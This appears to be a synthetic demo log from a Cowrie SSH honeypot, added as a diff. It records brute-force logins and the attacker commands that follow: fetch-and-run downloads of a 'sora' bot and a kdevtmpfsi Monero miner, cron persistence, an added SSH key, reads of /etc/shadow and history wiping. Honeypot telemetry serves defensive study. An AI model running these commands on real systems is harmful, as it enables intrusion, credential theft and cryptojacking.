+{"eventid": "cowrie.command.input", "session": "demo0024a9f1", "timestamp": "2026-11-16T12:07:54.978646+00:00", "input": "id; whoami; w"}
+{"eventid": "cowrie.command.input", "session": "demo0024a9f1", "timestamp": "2026-11-16T12:07:56.403758+00:00", "input": "mkdir -p ~/.ssh && echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC9x8Z2 root@bot' >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys"}
+{"eventid": "cowrie.command.input", "session": "demo0024a9f1", "timestamp": "2026-11-16T12:07:58.232985+00:00", "input": "cat /etc/passwd; cat /etc/shadow; ip a"}
+{"eventid": "cowrie.command.input", "session": "demo0024a9f1", "timestamp": "2026-11-16T12:08:00.416364+00:00", "input": "passwd root; unset HISTFILE; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo0024a9f1", "timestamp": "2026-11-16T12:08:01.416364+00:00", "duration": 15.24}
+{"eventid": "cowrie.session.connect", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:46.178822+00:00", "src_ip": "118.70.12.190", "src_port": 58000, "dst_port": 2222, "protocol": "ssh", "asn": 7552, "as_org": "Viettel Group", "country_code": "VN"}
+{"eventid": "cowrie.client.version", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:47.178822+00:00", "version": "SSH-2.0-libssh-0.8.7"}
+{"eventid": "cowrie.client.kex", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:47.678822+00:00", "hassh": "ec7378c1a82f5a8fc7c8b7a3"}
+{"eventid": "cowrie.login.failed", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:48.178822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:49.678822+00:00", "username": "postgres", "password": "postgres"}
+{"eventid": "cowrie.login.failed", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:51.178822+00:00", "username": "postgres", "password": "postgres"}
+{"eventid": "cowrie.login.failed", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:52.678822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.failed", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:54.178822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.success", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:55.678822+00:00", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.command.input", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:58.008493+00:00", "input": "cd /tmp || cd /var/run || cd /mnt; busybox wget http://203.0.113.19/bins/sora.x86 -O /tmp/sora; chmod 777 /tmp/sora; /tmp/sora"}
+{"eventid": "cowrie.session.file_download", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:28:58.508493+00:00", "url": "http://203.0.113.19/bins/sora.x86", "shasum": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "size": 48290}
+{"eventid": "cowrie.command.input", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:29:00.055249+00:00", "input": "rm -rf /tmp/sora ~/.bash_history; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo0030a9f1", "timestamp": "2026-11-16T14:29:01.055249+00:00", "duration": 14.88}
+{"eventid": "cowrie.session.connect", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:46.178822+00:00", "src_ip": "103.145.12.88", "src_port": 47875, "dst_port": 2222, "protocol": "ssh", "asn": 132203, "as_org": "Tencent Building", "country_code": "CN"}
+{"eventid": "cowrie.client.version", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:47.178822+00:00", "version": "SSH-2.0-OpenSSH_7.4"}
+{"eventid": "cowrie.client.kex", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:47.678822+00:00", "hassh": "4a22b1e98f0c11d4a7c8e901"}
+{"eventid": "cowrie.login.failed", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:48.178822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.failed", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:49.678822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.success", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:51.178822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.command.input", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:52.811510+00:00", "input": "uname -a; lscpu; free -m"}
+{"eventid": "cowrie.command.input", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:56.343024+00:00", "input": "ps aux | grep -E 'xmrig|kdevtmpfsi'; pkill -9 xmrig; killall -9 minerd"}
+{"eventid": "cowrie.command.input", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:57.912969+00:00", "input": "wget http://198.51.100.42:8080/kdevtmpfsi -O /tmp/kdevtmpfsi; chmod +x /tmp/kdevtmpfsi"}
+{"eventid": "cowrie.session.file_download", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:26:58.412969+00:00", "url": "http://198.51.100.42:8080/kdevtmpfsi", "shasum": "8f434346648f6b96df89dda901c5176b10a6d83961dd3c1ac88b59b2dc327aa4", "size": 48290}
+{"eventid": "cowrie.command.input", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:27:01.292938+00:00", "input": "/tmp/kdevtmpfsi --donate-level 1 -o stratum+tcp://pool.supportxmr.com:3333 -u 44AFFq5kSiGBoZ -k"}
+{"eventid": "cowrie.command.input", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:27:04.438013+00:00", "input": "crontab -l; echo '*/15 * * * * /tmp/kdevtmpfsi' | crontab -; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo003aa9f1", "timestamp": "2026-11-16T15:27:05.438013+00:00", "duration": 19.26}
+{"eventid": "cowrie.session.connect", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:46.178822+00:00", "src_ip": "118.70.12.190", "src_port": 34567, "dst_port": 2222, "protocol": "ssh", "asn": 7552, "as_org": "Viettel Group", "country_code": "VN"}
+{"eventid": "cowrie.client.version", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:47.178822+00:00", "version": "SSH-2.0-libssh-0.8.7"}
+{"eventid": "cowrie.client.kex", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:47.678822+00:00", "hassh": "ec7378c1a82f5a8fc7c8b7a3"}
+{"eventid": "cowrie.login.failed", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:48.178822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:49.678822+00:00", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.failed", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:51.178822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:52.678822+00:00", "username": "ubuntu", "password": "ubuntu"}
+{"eventid": "cowrie.login.failed", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:54.178822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.session.closed", "session": "demo001fa9f1", "timestamp": "2026-11-16T15:32:56.678822+00:00", "duration": 10.5}
+{"eventid": "cowrie.session.connect", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:46.178822+00:00", "src_ip": "103.145.12.88", "src_port": 59199, "dst_port": 2222, "protocol": "ssh", "asn": 132203, "as_org": "Tencent Building", "country_code": "CN"}
+{"eventid": "cowrie.client.version", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:47.178822+00:00", "version": "SSH-2.0-OpenSSH_7.4"}
+{"eventid": "cowrie.client.kex", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:47.678822+00:00", "hassh": "4a22b1e98f0c11d4a7c8e901"}
+{"eventid": "cowrie.login.failed", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:48.178822+00:00", "username": "ubuntu", "password": "ubuntu"}
+{"eventid": "cowrie.login.success", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:49.678822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.command.input", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:52.802782+00:00", "input": "cd /tmp || cd /var/run || cd /mnt; busybox wget http://203.0.113.19/bins/sora.x86 -O /tmp/sora; chmod 777 /tmp/sora; /tmp/sora"}
+{"eventid": "cowrie.session.file_download", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:53.302782+00:00", "url": "http://203.0.113.19/bins/sora.x86", "shasum": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "size": 1420980}
+{"eventid": "cowrie.command.input", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:56.182296+00:00", "input": "rm -rf /tmp/sora ~/.bash_history; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo0044a9f1", "timestamp": "2026-11-16T15:42:57.182296+00:00", "duration": 11.0}
+{"eventid": "cowrie.session.connect", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:46.178822+00:00", "src_ip": "185.220.101.7", "src_port": 51849, "dst_port": 2222, "protocol": "ssh", "asn": 205100, "as_org": "F3 Netze e.V.", "country_code": "DE"}
+{"eventid": "cowrie.client.version", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:47.178822+00:00", "version": "SSH-2.0-PUTTY"}
+{"eventid": "cowrie.client.kex", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:47.678822+00:00", "hassh": "b7812c99e0a123f4d5e6a7b8"}
+{"eventid": "cowrie.login.failed", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:48.178822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:49.678822+00:00", "username": "postgres", "password": "postgres"}
+{"eventid": "cowrie.login.failed", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:51.178822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.success", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:52.678822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.command.input", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:56.098120+00:00", "input": "cd /tmp || cd /var/run || cd /mnt; busybox wget http://203.0.113.19/bins/sora.x86 -O /tmp/sora; chmod 777 /tmp/sora; /tmp/sora"}
+{"eventid": "cowrie.session.file_download", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:56.598120+00:00", "url": "http://203.0.113.19/bins/sora.x86", "shasum": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "size": 1420980}
+{"eventid": "cowrie.command.input", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:48:59.823755+00:00", "input": "rm -rf /tmp/sora ~/.bash_history; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo003ea9f1", "timestamp": "2026-11-16T15:49:00.823755+00:00", "duration": 14.64}
+{"eventid": "cowrie.session.connect", "session": "demo002ca9f1", "timestamp": "2026-11-16T16:56:46.178822+00:00", "src_ip": "103.145.12.88", "src_port": 63926, "dst_port": 2222, "protocol": "ssh", "asn": 132203, "as_org": "Tencent Building", "country_code": "CN"}
+{"eventid": "cowrie.client.version", "session": "demo002ca9f1", "timestamp": "2026-11-16T16:56:47.178822+00:00", "version": "SSH-2.0-OpenSSH_7.4"}
+{"eventid": "cowrie.client.kex", "session": "demo002ca9f1", "timestamp": "2026-11-16T16:56:47.678822+00:00", "hassh": "4a22b1e98f0c11d4a7c8e901"}
+{"eventid": "cowrie.login.failed", "session": "demo002ca9f1", "timestamp": "2026-11-16T16:56:48.178822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.session.closed", "session": "demo002ca9f1", "timestamp": "2026-11-16T16:56:50.678822+00:00", "duration": 4.5}
+{"eventid": "cowrie.session.connect", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:46.178822+00:00", "src_ip": "118.70.12.190", "src_port": 33766, "dst_port": 2222, "protocol": "ssh", "asn": 7552, "as_org": "Viettel Group", "country_code": "VN"}
+{"eventid": "cowrie.client.version", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:47.178822+00:00", "version": "SSH-2.0-libssh-0.8.7"}
+{"eventid": "cowrie.client.kex", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:47.678822+00:00", "hassh": "ec7378c1a82f5a8fc7c8b7a3"}
+{"eventid": "cowrie.login.failed", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:48.178822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:49.678822+00:00", "username": "ubuntu", "password": "ubuntu"}
+{"eventid": "cowrie.login.failed", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:51.178822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:52.678822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:54.178822+00:00", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.success", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:55.678822+00:00", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.command.input", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:31:59.578197+00:00", "input": "uname -a; lscpu; free -m"}
+{"eventid": "cowrie.command.input", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:32:01.730019+00:00", "input": "ps aux | grep -E 'xmrig|kdevtmpfsi'; pkill -9 xmrig; killall -9 minerd"}
+{"eventid": "cowrie.command.input", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:32:04.580593+00:00", "input": "wget http://198.51.100.42:8080/kdevtmpfsi -O /tmp/kdevtmpfsi; chmod +x /tmp/kdevtmpfsi"}
+{"eventid": "cowrie.session.file_download", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:32:05.080593+00:00", "url": "http://198.51.100.42:8080/kdevtmpfsi", "shasum": "8f434346648f6b96df89dda901c5176b10a6d83961dd3c1ac88b59b2dc327aa4", "size": 1420980}
+{"eventid": "cowrie.command.input", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:32:05.669834+00:00", "input": "/tmp/kdevtmpfsi --donate-level 1 -o stratum+tcp://pool.supportxmr.com:3333 -u 44AFFq5kSiGBoZ -k"}
+{"eventid": "cowrie.command.input", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:32:08.340646+00:00", "input": "crontab -l; echo '*/15 * * * * /tmp/kdevtmpfsi' | crontab -; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo0012a9f1", "timestamp": "2026-11-16T17:32:09.340646+00:00", "duration": 23.16}
+{"eventid": "cowrie.session.connect", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:46.178822+00:00", "src_ip": "45.148.10.92", "src_port": 54397, "dst_port": 2222, "protocol": "ssh", "asn": 49505, "as_org": "Selectel Network", "country_code": "RU"}
+{"eventid": "cowrie.client.version", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:47.178822+00:00", "version": "SSH-2.0-Go"}
+{"eventid": "cowrie.client.kex", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:47.678822+00:00", "hassh": "92f1e2c5a18b9a0e12d3f4a1"}
+{"eventid": "cowrie.login.failed", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:48.178822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.failed", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:49.678822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.success", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:51.178822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.command.input", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:54.669611+00:00", "input": "uname -a; lscpu; free -m"}
+{"eventid": "cowrie.command.input", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:56.855182+00:00", "input": "ps aux | grep -E 'xmrig|kdevtmpfsi'; pkill -9 xmrig; killall -9 minerd"}
+{"eventid": "cowrie.command.input", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:58.610984+00:00", "input": "wget http://198.51.100.42:8080/kdevtmpfsi -O /tmp/kdevtmpfsi; chmod +x /tmp/kdevtmpfsi"}
+{"eventid": "cowrie.session.file_download", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:17:59.110984+00:00", "url": "http://198.51.100.42:8080/kdevtmpfsi", "shasum": "8f434346648f6b96df89dda901c5176b10a6d83961dd3c1ac88b59b2dc327aa4", "size": 1420980}
+{"eventid": "cowrie.command.input", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:18:01.546974+00:00", "input": "/tmp/kdevtmpfsi --donate-level 1 -o stratum+tcp://pool.supportxmr.com:3333 -u 44AFFq5kSiGBoZ -k"}
+{"eventid": "cowrie.command.input", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:18:05.106340+00:00", "input": "crontab -l; echo '*/15 * * * * /tmp/kdevtmpfsi' | crontab -; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo0018a9f1", "timestamp": "2026-11-16T18:18:06.106340+00:00", "duration": 19.93}
+{"eventid": "cowrie.session.connect", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:46.178822+00:00", "src_ip": "159.65.210.44", "src_port": 52430, "dst_port": 2222, "protocol": "ssh", "asn": 14061, "as_org": "DigitalOcean, LLC", "country_code": "US"}
+{"eventid": "cowrie.client.version", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:47.178822+00:00", "version": "SSH-2.0-libssh2_1.10.0"}
+{"eventid": "cowrie.client.kex", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:47.678822+00:00", "hassh": "ec7378c1a82f5a8fc7c8b7a3"}
+{"eventid": "cowrie.login.failed", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:48.178822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:49.678822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:51.178822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.failed", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:52.678822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.success", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:54.178822+00:00", "username": "ubuntu", "password": "ubuntu"}
+{"eventid": "cowrie.command.input", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:55.415046+00:00", "input": "uname -a; lscpu; free -m"}
+{"eventid": "cowrie.command.input", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:25:59.025286+00:00", "input": "ps aux | grep -E 'xmrig|kdevtmpfsi'; pkill -9 xmrig; killall -9 minerd"}
+{"eventid": "cowrie.command.input", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:26:02.802255+00:00", "input": "wget http://198.51.100.42:8080/kdevtmpfsi -O /tmp/kdevtmpfsi; chmod +x /tmp/kdevtmpfsi"}
+{"eventid": "cowrie.session.file_download", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:26:03.302255+00:00", "url": "http://198.51.100.42:8080/kdevtmpfsi", "shasum": "8f434346648f6b96df89dda901c5176b10a6d83961dd3c1ac88b59b2dc327aa4", "size": 1420980}
+{"eventid": "cowrie.command.input", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:26:05.854947+00:00", "input": "/tmp/kdevtmpfsi --donate-level 1 -o stratum+tcp://pool.supportxmr.com:3333 -u 44AFFq5kSiGBoZ -k"}
+{"eventid": "cowrie.command.input", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:26:09.108032+00:00", "input": "crontab -l; echo '*/15 * * * * /tmp/kdevtmpfsi' | crontab -; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo0008a9f1", "timestamp": "2026-11-16T22:26:10.108032+00:00", "duration": 23.93}
+{"eventid": "cowrie.session.connect", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:46.178822+00:00", "src_ip": "45.148.10.92", "src_port": 39562, "dst_port": 2222, "protocol": "ssh", "asn": 49505, "as_org": "Selectel Network", "country_code": "RU"}
+{"eventid": "cowrie.client.version", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:47.178822+00:00", "version": "SSH-2.0-Go"}
+{"eventid": "cowrie.client.kex", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:47.678822+00:00", "hassh": "92f1e2c5a18b9a0e12d3f4a1"}
+{"eventid": "cowrie.login.failed", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:48.178822+00:00", "username": "postgres", "password": "postgres"}
+{"eventid": "cowrie.login.failed", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:49.678822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.success", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:51.178822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.command.input", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:53.501489+00:00", "input": "cd /tmp || cd /var/run || cd /mnt; busybox wget http://203.0.113.19/bins/sora.x86 -O /tmp/sora; chmod 777 /tmp/sora; /tmp/sora"}
+{"eventid": "cowrie.session.file_download", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:54.001489+00:00", "url": "http://203.0.113.19/bins/sora.x86", "shasum": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "size": 1420980}
+{"eventid": "cowrie.command.input", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:56.792195+00:00", "input": "rm -rf /tmp/sora ~/.bash_history; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo0002a9f1", "timestamp": "2026-11-16T22:34:57.792195+00:00", "duration": 11.61}
+{"eventid": "cowrie.session.connect", "session": "demo0032a9f1", "timestamp": "2026-11-16T23:06:46.178822+00:00", "src_ip": "159.65.210.44", "src_port": 57996, "dst_port": 2222, "protocol": "ssh", "asn": 14061, "as_org": "DigitalOcean, LLC", "country_code": "US"}
+{"eventid": "cowrie.client.version", "session": "demo0032a9f1", "timestamp": "2026-11-16T23:06:47.178822+00:00", "version": "SSH-2.0-libssh2_1.10.0"}
+{"eventid": "cowrie.client.kex", "session": "demo0032a9f1", "timestamp": "2026-11-16T23:06:47.678822+00:00", "hassh": "ec7378c1a82f5a8fc7c8b7a3"}
+{"eventid": "cowrie.login.failed", "session": "demo0032a9f1", "timestamp": "2026-11-16T23:06:48.178822+00:00", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.failed", "session": "demo0032a9f1", "timestamp": "2026-11-16T23:06:49.678822+00:00", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.session.closed", "session": "demo0032a9f1", "timestamp": "2026-11-16T23:06:52.178822+00:00", "duration": 6.0}
+{"eventid": "cowrie.session.connect", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:46.178822+00:00", "src_ip": "118.70.12.190", "src_port": 64112, "dst_port": 2222, "protocol": "ssh", "asn": 7552, "as_org": "Viettel Group", "country_code": "VN"}
+{"eventid": "cowrie.client.version", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:47.178822+00:00", "version": "SSH-2.0-libssh-0.8.7"}
+{"eventid": "cowrie.client.kex", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:47.678822+00:00", "hassh": "ec7378c1a82f5a8fc7c8b7a3"}
+{"eventid": "cowrie.login.failed", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:48.178822+00:00", "username": "postgres", "password": "postgres"}
+{"eventid": "cowrie.login.failed", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:49.678822+00:00", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.success", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:51.178822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.command.input", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:52.304572+00:00", "input": "uname -a; lscpu; free -m"}
+{"eventid": "cowrie.command.input", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:54.166619+00:00", "input": "ps aux | grep -E 'xmrig|kdevtmpfsi'; pkill -9 xmrig; killall -9 minerd"}
+{"eventid": "cowrie.command.input", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:56.526264+00:00", "input": "wget http://198.51.100.42:8080/kdevtmpfsi -O /tmp/kdevtmpfsi; chmod +x /tmp/kdevtmpfsi"}
+{"eventid": "cowrie.session.file_download", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:57.026264+00:00", "url": "http://198.51.100.42:8080/kdevtmpfsi", "shasum": "8f434346648f6b96df89dda901c5176b10a6d83961dd3c1ac88b59b2dc327aa4", "size": 48290}
+{"eventid": "cowrie.command.input", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:49:59.382131+00:00", "input": "/tmp/kdevtmpfsi --donate-level 1 -o stratum+tcp://pool.supportxmr.com:3333 -u 44AFFq5kSiGBoZ -k"}
+{"eventid": "cowrie.command.input", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:50:03.359900+00:00", "input": "crontab -l; echo '*/15 * * * * /tmp/kdevtmpfsi' | crontab -; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo0026a9f1", "timestamp": "2026-11-17T01:50:04.359900+00:00", "duration": 18.18}
+{"eventid": "cowrie.session.connect", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:46.178822+00:00", "src_ip": "103.145.12.88", "src_port": 38728, "dst_port": 2222, "protocol": "ssh", "asn": 132203, "as_org": "Tencent Building", "country_code": "CN"}
+{"eventid": "cowrie.client.version", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:47.178822+00:00", "version": "SSH-2.0-OpenSSH_7.4"}
+{"eventid": "cowrie.client.kex", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:47.678822+00:00", "hassh": "4a22b1e98f0c11d4a7c8e901"}
+{"eventid": "cowrie.login.failed", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:48.178822+00:00", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:49.678822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.failed", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:51.178822+00:00", "username": "ubuntu", "password": "ubuntu"}
+{"eventid": "cowrie.login.failed", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:52.678822+00:00", "username": "ubuntu", "password": "ubuntu"}
+{"eventid": "cowrie.login.failed", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:54.178822+00:00", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.success", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:55.678822+00:00", "username": "ubuntu", "password": "ubuntu"}
+{"eventid": "cowrie.command.input", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:58.567884+00:00", "input": "cd /tmp || cd /var/run || cd /mnt; busybox wget http://203.0.113.19/bins/sora.x86 -O /tmp/sora; chmod 777 /tmp/sora; /tmp/sora"}
+{"eventid": "cowrie.session.file_download", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:20:59.067884+00:00", "url": "http://203.0.113.19/bins/sora.x86", "shasum": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "size": 1420980}
+{"eventid": "cowrie.command.input", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:21:00.874880+00:00", "input": "rm -rf /tmp/sora ~/.bash_history; history -c"}
+{"eventid": "cowrie.session.closed", "session": "demo002ba9f1", "timestamp": "2026-11-17T02:21:01.874880+00:00", "duration": 15.7}
+{"eventid": "cowrie.session.connect", "session": "demo001ca9f1", "timestamp": "2026-11-17T06:48:46.178822+00:00", "src_ip": "118.70.12.190", "src_port": 53286, "dst_port": 2222, "protocol": "ssh", "asn": 7552, "as_org": "Viettel Group", "country_code": "VN"}
+{"eventid": "cowrie.client.version", "session": "demo001ca9f1", "timestamp": "2026-11-17T06:48:47.178822+00:00", "version": "SSH-2.0-libssh-0.8.7"}
+{"eventid": "cowrie.client.kex", "session": "demo001ca9f1", "timestamp": "2026-11-17T06:48:47.678822+00:00", "hassh": "ec7378c1a82f5a8fc7c8b7a3"}
+{"eventid": "cowrie.login.failed", "session": "demo001ca9f1", "timestamp": "2026-11-17T06:48:48.178822+00:00", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.failed", "session": "demo001ca9f1", "timestamp": "2026-11-17T06:48:49.678822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
+{"eventid": "cowrie.login.failed", "session": "demo001ca9f1", "timestamp": "2026-11-17T06:48:51.178822+00:00", "username": "ubuntu", "password": "ubuntu"}
+{"eventid": "cowrie.login.failed", "session": "demo001ca9f1", "timestamp": "2026-11-17T06:48:52.678822+00:00", "username": "root", "password": "P@ssw0rd2026!Corp"}
